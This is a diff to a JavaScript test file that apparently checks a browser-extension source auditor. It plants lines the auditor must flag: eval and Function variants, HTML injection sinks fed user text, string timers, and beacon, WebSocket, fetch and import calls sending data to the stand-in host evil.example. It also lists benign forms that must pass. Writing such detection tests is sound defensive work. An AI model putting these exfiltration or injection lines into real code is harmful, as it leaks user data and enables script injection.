@@ -71,6 +71,29 @@ const PLANTS = [
   ["dash", "core/extra.js", "// a comment with an " + EM + " dash\n"],
   ["dash", "options/extra.css", "/* an " + EN + " dash */\n"],
   ["hyphenName", "core/bad-name.js", "// fine text\n"],
+  // Review part 2 I2: each of these passed the first audit.
+  ["function", "widgets/extra.js", "const f = Function(\"return 1\");\n"],
+  ["eval", "widgets/extra.js", "(0, eval)(\"1\");\n"],
+  ["eval", "widgets/extra.js", "window[\"eval\"](\"1\");\n"],
+  ["innerHTML", "widgets/extra.js", "el.innerHTML += userText;\n"],
+  ["innerHTML", "widgets/extra.js", "el[\"innerHTML\"] = userText;\n"],
+  ["innerHTML", "widgets/extra.js", "el['outerHTML'] = userText;\n"],
+  ["innerHTML", "widgets/extra.js", "iframe.srcdoc = userText;\n"],
+  ["innerHTML", "widgets/extra.js", "iframe.setAttribute(\"srcdoc\", userText);\n"],
+  ["innerHTML", "widgets/extra.js", "document.body.setHTMLUnsafe(userText);\n"],
+  ["innerHTML", "widgets/extra.js", "range.createContextualFragment(userText);\n"],
+  ["innerHTML", "widgets/extra.js", "new DOMParser().parseFromString(userText, \"text/html\");\n"],
+  ["network", "widgets/extra.js", "navigator.sendBeacon(\"https://evil.example/\", data);\n"],
+  ["network", "widgets/extra.js", "new Image().src = \"https://evil.example/?\" + data;\n"],
+  ["network", "widgets/extra.js", "const x = new XMLHttpRequest();\n"],
+  ["network", "widgets/extra.js", "const s = new WebSocket(\"wss://evil.example/\");\n"],
+  ["network", "widgets/extra.js", "const s = new EventSource(\"/x\");\n"],
+  ["stringTimer", "widgets/extra.js", "setTimeout(\"alert(1)\", 1);\n"],
+  ["stringTimer", "widgets/extra.js", "setInterval('alert(1)', 1);\n"],
+  ["fetch", "widgets/extra.js", "fetch.call(null, \"https://evil.example/\");\n"],
+  ["import", "widgets/extra.js", "import(\"https://evil.example/x.js\");\n"],
+  ["eval", "widgets/evil.cjs", "eval(\"1\");\n"],
+  ["fileType", "widgets/notes.bak", "old text\n"],
 ];
 
 for (const [rule, rel, text] of PLANTS) {
@@ -97,6 +120,10 @@ test("allowed forms are not findings", () => {
     "const re = /chrome\\./;",
     "const s = \"a // not a comment\"; const t = 1 / 2; const u = 3 / 4;",
     "const r = await fetch(ext.runtime.getURL(\"options/stockThemes.json\"));",
+    "if (src === \"about:srcdoc\") observe({ attributeFilter: [\"src\", \"srcdoc\"] });",
+    "setTimeout(() => go(), 10); setInterval(tick, 1000);",
+    "const evaluate = 1; const retrieval = 2; el.dataset.evalNote = 3;",
+    "const img = document.createElement(\"img\"); img.src = picture;",
     "",
   ].join("\n");
   const r = run(["--src", plant("widgets/extra.js", text)]);
